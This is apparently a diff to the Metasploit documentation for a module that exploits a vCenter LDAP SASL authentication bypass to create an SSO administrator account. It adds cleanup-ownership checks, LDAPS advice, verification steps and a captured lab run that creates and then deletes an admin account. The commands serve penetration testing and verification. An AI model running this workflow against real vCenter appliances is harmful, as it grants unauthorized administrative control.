@@ -38,13 +38,35 @@ success with an empty, access-filtered result does not establish vulnerability.
 and verifies the password using a separate LDAP connection. With the default
 `DELETE_CREDS false`, it records the created credentials in the Framework database
 when connected. An incomplete provisioning attempt triggers cleanup of the newly
-created account.
+created account. The initial LDAP Add includes a random `description` value used
+to identify this run's entry. The module reads back its `objectGUID` and checks
+both values before cleanup. If the Add response is lost, it reconnects through
+the bypass and looks for that marker before attempting removal. The ownership
+reads and LDAP writes are separate operations; concurrent directory changes
+after a read cannot be prevented.
+
+The transport defaults are `SSL false` and `RPORT 389`. With these settings,
+`ADD_ADMIN` sends the new account's password in plaintext during creation and
+again during the separate password-verification bind. Use LDAPS for account
+creation:
+
+```text
+set SSL true
+set RPORT 636
+```
+
+LDAPS encrypts these exchanges, but the current Framework LDAP client does not
+verify the server certificate or hostname. It therefore protects against passive
+capture without authenticating the server against an active intermediary.
+`DELETE_CREDS true` removes the account after verification; it does not change
+the transport protection.
 
 ## Verification Steps
 
 1. Start `msfconsole`.
 1. Run `use auxiliary/admin/vmware/vcenter_ldap_sasl_auth_bypass`.
 1. Run `set RHOSTS <vcenter-address>`.
+1. Run `set SSL true` and `set RPORT 636` to use the recommended LDAPS transport.
 1. Set `CLAIM_UPN` if the SSO domain or administrator principal differs from the
    default.
 1. Run `check`. On a vulnerable appliance, expect `Vulnerable` and a reason
@@ -58,7 +80,8 @@ created account.
    records from this run.
 1. Run the same action again with the same username. It should succeed again,
    confirming that the prior account was removed.
-1. Repeat with `set SSL true` and `set RPORT 636` to exercise LDAPS.
+1. To exercise plaintext LDAP as well, repeat with `set SSL false` and
+   `set RPORT 389`.
 1. If a patched control is available, repeat `check` against it. It must not report `Vulnerable`.
    An unrecognized principal or an inconclusive access comparison returns
    `Detected` rather than asserting that the target is patched.
@@ -99,43 +122,56 @@ policy.
 Defaults to `false`. When enabled for `ADD_ADMIN`, the module skips credential
 database storage, removes its new account from Administrators, and deletes the
 directory entry after verification. JSON evidence of the authentication bypass
-is saved in either mode. Cleanup failures identify the account DN for manual
-removal. With the default setting, the verified account remains available for
+is saved in either mode. Cleanup checks the account's ownership before changing
+membership or deleting it, then reads back the entry and group to confirm removal.
+An otherwise successful temporary-account action fails if cleanup cannot be
+confirmed. Cleanup failures identify the account DN for manual inspection and
+removal; they do not replace an earlier provisioning failure. With the default
+setting, the verified account remains available for
 use through normal vCenter authentication, and its credentials are recorded in
-the Framework database when connected.
+the Framework database when connected. If an active database returns no login
+record, the module warns the operator. The verified credentials are also printed
+to the console.
 
 ## Scenarios
 
-### vCenter Server 8.0.2.00400 - temporary SSO administrator over LDAP
+### vCenter Server 8.0.2.00400 - temporary SSO administrator over LDAPS
 
 This run used an appliance with an embedded Platform Services Controller and
 the `vsphere.local` SSO domain. The module verified the bypass, created an SSO
 administrator, verified group membership and password authentication, and removed
-the temporary account. The captured output below has terminal colors removed
-and the lab address replaced with `192.0.2.235`. The Framework database was
-disabled, so credential persistence was not tested.
+the temporary account. A second run reused the same username successfully. The
+captured output below has terminal colors removed and the lab address replaced
+with `192.0.2.235`. The Framework database was disabled, so credential persistence
+was not tested.
 
 ```text
-resource (/tmp/cve-2026-123903-verbose-run.rc)> use auxiliary/admin/vmware/vcenter_ldap_sasl_auth_bypass
+resource (/tmp/cve-2026-123903-cleanup-retest.rc)> use auxiliary/admin/vmware/vcenter_ldap_sasl_auth_bypass
 [*] Setting default action PROVE - view all 2 actions with the show actions command
-resource (/tmp/cve-2026-123903-verbose-run.rc)> set RHOSTS 192.0.2.235
+resource (/tmp/cve-2026-123903-cleanup-retest.rc)> set RHOSTS 192.0.2.235
 RHOSTS => 192.0.2.235
-resource (/tmp/cve-2026-123903-verbose-run.rc)> set ACTION ADD_ADMIN
+resource (/tmp/cve-2026-123903-cleanup-retest.rc)> set SSL true
+[!] Changing the SSL option's value may require changing RPORT!
+SSL => true
+resource (/tmp/cve-2026-123903-cleanup-retest.rc)> set RPORT 636
+RPORT => 636
+resource (/tmp/cve-2026-123903-cleanup-retest.rc)> set ACTION ADD_ADMIN
 ACTION => ADD_ADMIN
-resource (/tmp/cve-2026-123903-verbose-run.rc)> set DELETE_CREDS true
+resource (/tmp/cve-2026-123903-cleanup-retest.rc)> set DELETE_CREDS true
 DELETE_CREDS => true
-resource (/tmp/cve-2026-123903-verbose-run.rc)> set VERBOSE true
-VERBOSE => true
-resource (/tmp/cve-2026-123903-verbose-run.rc)> run
+resource (/tmp/cve-2026-123903-cleanup-retest.rc)> set NEW_USERNAME camelia.hammes
+NEW_USERNAME => camelia.hammes
+resource (/tmp/cve-2026-123903-cleanup-retest.rc)> check
+[+] 192.0.2.235:636 - The target is vulnerable. A rejected SASL bind as administrator@vsphere.local exposed protected vmdir data on the same connection
+resource (/tmp/cve-2026-123903-cleanup-retest.rc)> run verbose=true
 [*] Running module against 192.0.2.235
 [*] Running automatic check ("set AutoCheck false" to disable)
 [+] The target is vulnerable. A rejected SASL bind as administrator@vsphere.local exposed protected vmdir data on the same connection
 [+] A rejected SASL bind as administrator@vsphere.local exposed protected vmdir data on the same connection
-[+] Saved authentication evidence to /tmp/msf-cve-2026-123903/loot/20261216125538_default_192.0.2.235_vmware.vmdir.lda_221546.json
-[*] Creating SSO account daniell.berge@vsphere.local
+[+] Saved authentication evidence to /tmp/msf-cve-2026-123903/loot/20261217133833_default_192.0.2.235_vmware.vmdir.lda_287134.json
+[*] Creating SSO account camelia.hammes@vsphere.local
 [+] Verified the temporary SSO administrator account
-[+] Remove cn=daniell.berge,cn=Users,dc=vsphere,dc=local from Administrators completed
-[+] Delete cn=daniell.berge,cn=Users,dc=vsphere,dc=local completed
+[+] Remove cn=camelia.hammes,cn=Users,dc=vsphere,dc=local from Administrators completed
+[+] Delete cn=camelia.hammes,cn=Users,dc=vsphere,dc=local completed
 [*] Auxiliary module execution completed
-resource (/tmp/cve-2026-123903-verbose-run.rc)> exit -y
 ```
